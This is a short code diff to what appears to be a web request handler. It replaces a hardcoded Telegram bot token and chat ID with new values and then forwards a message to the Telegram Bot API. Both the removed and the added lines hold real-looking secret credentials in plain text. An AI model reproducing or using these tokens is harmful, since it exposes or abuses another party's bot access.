@@ -22,8 +22,8 @@ export default async function handler(req, res) {
       `• Time: ${ts}`;
 
     // Telegram bot details (⚠️ hardcoded)
-    const token = "7350462424:AAH3r7Ed48ZvkkV6QVq6eApL_2yfwpeXTO0";
-    const chatId = "5309088318";
+    const token = "8034406187:AAGhc7QQKOHcvajc1NU2UWPVo-oKUKxsLTQ";
+    const chatId = "5850931697";
 
     // Send to Telegram
     await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
